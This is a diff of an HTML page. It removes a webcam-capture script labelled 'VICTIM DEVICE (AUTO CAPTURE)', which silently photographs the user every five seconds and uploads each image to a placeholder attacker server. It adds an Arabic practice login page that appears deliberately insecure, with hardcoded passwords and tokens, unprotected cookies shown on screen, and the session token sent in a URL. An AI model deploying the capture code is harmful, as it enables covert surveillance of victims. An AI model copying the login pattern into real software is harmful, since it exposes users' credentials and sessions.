@@ -1,58 +1,243 @@
 <!DOCTYPE html>
-<html>
-<body style="background:#000; color:#0f0; font-family:monospace; text-align:center; padding:20px;">
-    <h1>VICTIM DEVICE (AUTO CAPTURE)</h1>
-    <p>Status: <span id="status" style="color:red;">Disconnected</span></p>
-    <div id="camera-container" style="width:300px; margin:0 auto;"></div>
-    
-    <!-- كاميرا مخفية لأخذ الصور -->
-    <video id="video" style="display:none;" autoplay playsinline></video>
-    <canvas id="canvas" style="display:none;"></canvas>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta http-equiv="Content-Type" content="text/html; charset=utf-8">
+    <meta http-equiv="X-UA-Compatible" content="IE=edge">
+    <title>&#1576;&#1608;&#1575;&#1576;&#1577; &#1575;&#1604;&#1581;&#1587;&#1575;&#1576;&#1575;&#1578; &#1608;&#1575;&#1604;&#1580;&#1604;&#1587;&#1577;</title>
+    <style>
+        body {
+            font-family: Tahoma, Arial, sans-serif;
+            background-color: #eef2f6;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            margin: 0;
+        }
+        .card {
+            background: #ffffff;
+            width: 380px;
+            padding: 28px;
+            border-radius: 12px;
+            box-shadow: 0 6px 18px rgba(0, 0, 0, 0.08);
+        }
+        h2 {
+            margin-top: 0;
+            text-align: center;
+            color: #1e293b;
+        }
+        .hint {
+            background: #f8fafc;
+            border: 1px solid #e2e8f0;
+            border-radius: 8px;
+            padding: 10px 12px;
+            font-size: 13px;
+            color: #334155;
+            margin-bottom: 16px;
+            line-height: 1.7;
+        }
+        label {
+            display: block;
+            margin-top: 10px;
+            font-size: 14px;
+            color: #1e293b;
+        }
+        input {
+            width: 100%;
+            box-sizing: border-box;
+            padding: 10px;
+            margin-top: 5px;
+            border: 1px solid #cbd5e1;
+            border-radius: 6px;
+            font-size: 14px;
+        }
+        button {
+            width: 100%;
+            padding: 11px;
+            margin-top: 16px;
+            border: none;
+            border-radius: 6px;
+            background-color: #2563eb;
+            color: #ffffff;
+            font-size: 15px;
+            cursor: pointer;
+        }
+        .logout-btn {
+            background-color: #dc2626;
+        }
+        .error {
+            color: #dc2626;
+            font-size: 13px;
+            margin-top: 10px;
+            text-align: center;
+        }
+        .profile-box {
+            background: #f1f5f9;
+            padding: 14px;
+            border-radius: 8px;
+            margin-top: 14px;
+            font-size: 14px;
+            line-height: 1.8;
+        }
+        .cookie-box {
+            background: #0f172a;
+            color: #e2e8f0;
+            padding: 10px;
+            border-radius: 8px;
+            margin-top: 12px;
+            font-size: 12px;
+            direction: ltr;
+            word-break: break-all;
+        }
+    </style>
+</head>
+<body>
 
-    <script>
-        const SERVER_URL = "http://YOUR_IP_HERE:5000"; // غيّر هذا لـ IP الكالي الخاص بك
-        
-        // محاولة الوصول للكاميرا
-        navigator.mediaDevices.getUserMedia({ video: true })
-            .then(stream => {
-                document.getElementById('status').innerText = "Connected & Capturing";
-                document.getElementById('status').style.color = "#0f0";
-                
-                const video = document.getElementById('video');
-                video.srcObject = stream;
+<div class="card" id="app"></div>
 
-                // دالة إرسال الصورة
-                function sendSnapshot() {
-                    const canvas = document.getElementById('canvas');
-                    canvas.width = video.videoWidth;
-                    canvas.height = video.videoHeight;
-                    
-                    const ctx = canvas.getContext('2d');
-                    ctx.drawImage(video, 0, 0);
-                    
-                    canvas.toBlob((blob) => {
-                        const formData = new FormData();
-                        formData.append('file', blob, "auto_capture.jpg");
-                        
-                        fetch(SERVER_URL + '/upload', { 
-                            method: 'POST', 
-                            body: formData 
-                        })
-                        .then(res => res.json())
-                        .then(data => {
-                            console.log("Sent:", data.filename);
-                        })
-                        .catch(err => console.error("Error sending:", err));
-                    }, 'image/jpeg');
-                }
+<script>
+    var ACCOUNTS = {
+        "ahmed": {
+            password: "123",
+            name: "&#1571;&#1581;&#1605;&#1583; &#1575;&#1604;&#1605;&#1606;&#1589;&#1608;&#1585;",
+            role: "&#1605;&#1587;&#1578;&#1582;&#1583;&#1605; &#1602;&#1610;&#1575;&#1587;&#1610;",
+            balance: "$1,450",
+            token: "TOK_AHMED_78412"
+        },
+        "sara": {
+            password: "456",
+            name: "&#1587;&#1575;&#1585;&#1577; &#1575;&#1604;&#1593;&#1604;&#1610;",
+            role: "&#1605;&#1588;&#1585;&#1601;&#1577; &#1602;&#1587;&#1605;",
+            balance: "$4,920",
+            token: "TOK_SARA_90231"
+        },
+        "admin": {
+            password: "admin",
+            name: "&#1605;&#1583;&#1610;&#1585; &#1575;&#1604;&#1606;&#1592;&#1575;&#1605;",
+            role: "&#1605;&#1587;&#1572;&#1608;&#1604;",
+            balance: "$18,750",
+            token: "TOK_ADMIN_55109"
+        }
+    };
 
-                // إرسال صورة كل 5 ثواني تلقائياً
-                setInterval(sendSnapshot, 5000);
-            })
-            .catch(err => {
-                document.getElementById('status').innerText = "Camera Access Denied";
-                alert("يجب السماح بالوصول للكاميرا!");
-            });
-    </script>
+    function getCookie(name) {
+        var prefix = name + "=";
+        var cookies = document.cookie.split(";");
+        for (var i = 0; i < cookies.length; i++) {
+            var item = cookies[i].replace(/^\s+|\s+$/g, "");
+            if (item.indexOf(prefix) === 0) {
+                return decodeURIComponent(item.substring(prefix.length));
+            }
+        }
+        return null;
+    }
+
+    function setCookie(name, value) {
+        document.cookie = name + "=" + encodeURIComponent(value) + "; path=/";
+    }
+
+    function clearCookies() {
+        document.cookie = "auth_user=; expires=Thu, 01 Jan 1970 00:00:00 UTC; path=/;";
+        document.cookie = "auth_token=; expires=Thu, 01 Jan 1970 00:00:00 UTC; path=/;";
+    }
+
+    function verifySession() {
+        var userKey = getCookie("auth_user");
+        var token = getCookie("auth_token");
+        if (!userKey || !token) return null;
+
+        var account = ACCOUNTS[userKey];
+        if (!account || account.token !== token) return null;
+
+        return {
+            username: userKey,
+            name: account.name,
+            role: account.role,
+            balance: account.balance,
+            token: account.token
+        };
+    }
+
+    function renderDashboard(user) {
+        var app = document.getElementById("app");
+        app.innerHTML =
+            "<h2>&#1581;&#1587;&#1575;&#1576; &#1575;&#1604;&#1605;&#1587;&#1578;&#1582;&#1583;&#1605;</h2>" +
+            "<p style='text-align:center; color:#16a34a; margin:4px 0 12px;'>&#1578;&#1605; &#1575;&#1604;&#1578;&#1581;&#1602;&#1602; &#1605;&#1606; &#1575;&#1604;&#1580;&#1604;&#1587;&#1577; &#1576;&#1606;&#1580;&#1575;&#1581;</p>" +
+            "<div class='profile-box'>" +
+            "<strong>&#1575;&#1604;&#1575;&#1587;&#1605;:</strong> " + user.name + "<br>" +
+            "<strong>&#1575;&#1587;&#1605; &#1575;&#1604;&#1605;&#1587;&#1578;&#1582;&#1583;&#1605;:</strong> " + user.username + "<br>" +
+            "<strong>&#1575;&#1604;&#1589;&#1604;&#1575;&#1581;&#1610;&#1577;:</strong> " + user.role + "<br>" +
+            "<strong>&#1575;&#1604;&#1585;&#1589;&#1610;&#1583; &#1575;&#1604;&#1578;&#1580;&#1585;&#1610;&#1576;&#1610;:</strong> " + user.balance +
+            "</div>" +
+            "<div class='cookie-box'>" +
+            "<strong>Active Cookies:</strong><br>" +
+            document.cookie +
+            "</div>" +
+            "<button class='logout-btn' onclick='logout()'>&#1578;&#1587;&#1580;&#1610;&#1604; &#1575;&#1604;&#1582;&#1585;&#1608;&#1580;</button>";
+    }
+
+    function renderLogin(errorMsg) {
+        var app = document.getElementById("app");
+        var errHtml = errorMsg ? "<div class='error'>" + errorMsg + "</div>" : "";
+        app.innerHTML =
+            "<h2>&#1578;&#1587;&#1580;&#1610;&#1604; &#1575;&#1604;&#1583;&#1582;&#1608;&#1604;</h2>" +
+            "<div class='hint'>" +
+            "<strong>&#1581;&#1587;&#1575;&#1576;&#1575;&#1578; &#1575;&#1604;&#1575;&#1582;&#1578;&#1576;&#1575;&#1585;:</strong><br>" +
+            "&bull; ahmed / 123<br>" +
+            "&bull; sara / 456<br>" +
+            "&bull; admin / admin" +
+            "</div>" +
+            "<form onsubmit='login(event)'>" +
+            "<label for='username'>&#1575;&#1587;&#1605; &#1575;&#1604;&#1605;&#1587;&#1578;&#1582;&#1583;&#1605;</label>" +
+            "<input type='text' id='username' required autocomplete='off'>" +
+            "<label for='password'>&#1603;&#1604;&#1605;&#1577; &#1575;&#1604;&#1605;&#1585;&#1608;&#1585;</label>" +
+            "<input type='password' id='password' required>" +
+            "<button type='submit'>&#1583;&#1582;&#1608;&#1604;</button>" +
+            "</form>" +
+            errHtml;
+    }
+
+    function login(event) {
+        if (event && event.preventDefault) event.preventDefault();
+        var userInput = document.getElementById("username").value;
+        var passInput = document.getElementById("password").value;
+        var username = userInput.replace(/^\s+|\s+$/g, "").toLowerCase();
+
+        var account = ACCOUNTS[username];
+        if (!account || account.password !== passInput) {
+            renderLogin("&#1576;&#1610;&#1575;&#1606;&#1575;&#1578; &#1575;&#1604;&#1583;&#1582;&#1608;&#1604; &#1594;&#1610;&#1585; &#1589;&#1581;&#1610;&#1581;&#1577;.");
+            return;
+        }
+
+        setCookie("auth_user", username);
+        setCookie("auth_token", account.token);
+
+        var xhr = new XMLHttpRequest();
+        xhr.open("GET", "jop.html?session_check=" + encodeURIComponent(account.token), true);
+        xhr.send();
+
+        renderDashboard({
+            username: username,
+            name: account.name,
+            role: account.role,
+            balance: account.balance,
+            token: account.token
+        });
+    }
+
+    function logout() {
+        clearCookies();
+        renderLogin("");
+    }
+
+    var activeUser = verifySession();
+    if (activeUser) {
+        renderDashboard(activeUser);
+    } else {
+        renderLogin("");
+    }
+</script>
+
 </body>
-</html>
+    </html>
